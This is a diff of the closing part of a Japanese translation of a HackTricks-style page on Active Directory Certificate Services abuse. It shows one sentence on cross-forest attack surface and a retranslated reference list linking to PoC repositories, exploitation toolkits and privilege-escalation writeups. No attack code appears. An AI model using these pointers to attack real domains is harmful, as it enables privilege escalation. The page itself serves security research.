+どちらのシナリオでも、あるフォレストから別のフォレストへの**攻撃対象領域の拡大**につながります。証明書テンプレートの設定を悪用すると、攻撃者が外部ドメインで追加の権限を取得できる可能性があります。<sup>[[6]](#references)</sup>
 
 
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
 - [1] [aniqfakhrul/CVE-2026-54121 PoC リポジトリ](https://github.com/aniqfakhrul/CVE-2026-54121)
-- [2] [H0j3n - Certighost の技術分析](https://gist.github.com/H0j3n/a5ef2609b5f2944ac2390a191a534c26)
-- [3] [Certify 2.0 – SpecterOps Blog](https://specterops.io/blog/2025/08/11/certify-2-0/)
+- [2] [H0j3n - Certighost 技術分析](https://gist.github.com/H0j3n/a5ef2609b5f2944ac2390a191a534c26)
+- [3] [Certify 2.0 – SpecterOps ブログ](https://specterops.io/blog/2025/08/11/certify-2-0/)
 - [4] [GhostPack/Certify](https://github.com/GhostPack/Certify)
 - [5] [GhostPack/Rubeus](https://github.com/GhostPack/Rubeus)
-- [6] [SpecterOps – Certified Pre-Owned: Active Directory Certificate Services の悪用](https://specterops.io/wp-content/uploads/sites/3/2022/06/Certified_Pre-Owned.pdf)
-- [7] [Oliver Lyak – Certipy 4.0: ESC9、ESC10、BloodHound GUI、新しい認証および要求 method など](https://research.ifcr.dk/certipy-4-0-esc9-esc10-bloodhound-gui-new-authentication-and-request-methods-and-more-7237d88061f7)
-- [8] [SpecterOps – Shadow Credentials: Key Trust Account Mapping を悪用したアカウント乗っ取り](https://specterops.io/blog/2021/06/17/shadow-credentials-abusing-key-trust-account-mapping-for-account-takeover/)
-- [9] [CQure Academy – Enhanced Key (mis)Usage の物語](https://cqureacademy.com/blog/enhanced-key-usage)
-- [10] [Compass Security – RPC 経由で AD Certificate Services に relay する](https://blog.compass-security.com/2022/11/relaying-to-ad-certificate-services-over-rpc/)
-- [11] [hajo – ESC12: YubiHSM を使った ADCS CA への shell access](https://pkiblog.knobloch.info/esc12-shell-access-to-adcs-ca-with-yubihsm)
+- [6] [SpecterOps – Certified Pre-Owned: Active Directory 証明書サービスの悪用](https://specterops.io/wp-content/uploads/sites/3/2022/06/Certified_Pre-Owned.pdf)
+- [7] [Oliver Lyak – Certipy 4.0: ESC9、ESC10、BloodHound GUI、新しい認証・要求メソッドなど](https://research.ifcr.dk/certipy-4-0-esc9-esc10-bloodhound-gui-new-authentication-and-request-methods-and-more-7237d88061f7)
+- [8] [SpecterOps – シャドウ資格情報: Key Trust アカウントマッピングを悪用したアカウント乗っ取り](https://specterops.io/blog/2021/06/17/shadow-credentials-abusing-key-trust-account-mapping-for-account-takeover/)
+- [9] [CQure Academy – Enhanced Key の（誤）使用にまつわる物語](https://cqureacademy.com/blog/enhanced-key-usage)
+- [10] [Compass Security – RPC 経由での AD 証明書サービスへのリレー](https://blog.compass-security.com/2022/11/relaying-to-ad-certificate-services-over-rpc/)
+- [11] [hajo – ESC12: YubiHSM を使用した ADCS CA へのシェルアクセス](https://pkiblog.knobloch.info/esc12-shell-access-to-adcs-ca-with-yubihsm)
 - [12] [SpecterOps – ADCS ESC13 の悪用手法](https://specterops.io/blog/2024/02/14/adcs-esc13-abuse-technique/)
 - [13] [SpecterOps – ADCS ESC14 の悪用手法](https://specterops.io/blog/2024/02/28/adcs-esc14-abuse-technique/)
-- [14] [Certipy Wiki – Privilege Escalation（ESC1-ESC17）](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation)
-- [15] [TrustedSec – EKUwu: ありふれた AD CS ESC ではない](https://trustedsec.com/blog/ekuwu-not-just-another-ad-cs-esc)
+- [14] [Certipy Wiki – 権限昇格（ESC1～ESC17）](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation)
+- [15] [TrustedSec – EKUwu: AD CS の単なる別の ESC ではない](https://trustedsec.com/blog/ekuwu-not-just-another-ad-cs-esc)
 - [16] [Furious5 – AD CS ESC16: 設定ミスと悪用](https://medium.com/@muneebnawaz3849/ad-cs-esc16-misconfiguration-and-exploitation-9264e022a8c6)
-- [17] [Charlie Clark – 「Delegate 2 Thyself」の再検討](https://exploit.ph/revisiting-delegate-2-thyself.html)
-- [18] [incredibleindishell/Certi-Bhai – IIS AD CS enrollment の PoC](https://github.com/incredibleindishell/Certi-Bhai/blob/main/IIS_Privilege_escalation/cert.aspx)
-- [19] [Mannu Linux – AD CS RPC Endpoint 経由での IIS AppPool からの Privilege Escalation](https://mannulinux.org/2026/08/Privilege-escalation-from-IIS-AppPool-to-NT-AuthoritySYSTEM-via-AD-CS-RPC-endpoint.html)
-- [20] [Microsoft – Application Pool Identities](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities)
+- [17] [Charlie Clark – 「Delegate 2 Thyself」を再検討する](https://exploit.ph/revisiting-delegate-2-thyself.html)
+- [18] [incredibleindishell/Certi-Bhai – IIS AD CS 登録の PoC](https://github.com/incredibleindishell/Certi-Bhai/blob/main/IIS_Privilege_escalation/cert.aspx)
+- [19] [Mannu Linux – AD CS RPC エンドポイントを介した IIS AppPool からの権限昇格](https://mannulinux.org/2026/08/Privilege-escalation-from-IIS-AppPool-to-NT-AuthoritySYSTEM-via-AD-CS-RPC-endpoint.html)
+- [20] [Microsoft – アプリケーションプール ID](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities)
 - [21] [Microsoft – ICertRequest::Submit](https://learn.microsoft.com/en-us/windows/win32/api/certcli/nf-certcli-icertrequest-submit)
-- [22] [Microsoft Open Specifications – S4U2self](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-sfu/02636893-7a1f-4357-af9a-b672e3e3de13)
-- [23] [OpenSSL – pkcs12 command](https://docs.openssl.org/3.6/man1/openssl-pkcs12/)
-- [24] [Microsoft – Certification Services の監査](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/audit-certification-services)
-- [25] [Microsoft – イベント 4768: Kerberos 認証 ticket が要求された](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4768)
-- [26] [Microsoft – イベント 4769: Kerberos service ticket が要求された](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4769)
-- [27] [incredibleindishell/Certi-Bhai – AD CS PowerShell exploitation toolkit](https://github.com/incredibleindishell/Certi-Bhai)
+- [22] [Microsoft オープン仕様 – S4U2self](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-sfu/02636893-7a1f-4357-af9a-b672e3e3de13)
+- [23] [OpenSSL – pkcs12 コマンド](https://docs.openssl.org/3.6/man1/openssl-pkcs12/)
+- [24] [Microsoft – 監査証明書サービス](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/audit-certification-services)
+- [25] [Microsoft – イベント 4768: Kerberos 認証チケットが要求されました](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4768)
+- [26] [Microsoft – イベント 4769: Kerberos サービスチケットが要求されました](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4769)
+- [27] [incredibleindishell/Certi-Bhai – AD CS PowerShell 悪用ツールキット](https://github.com/incredibleindishell/Certi-Bhai)
 
 {{#include ../../../banners/hacktricks-training.md}}
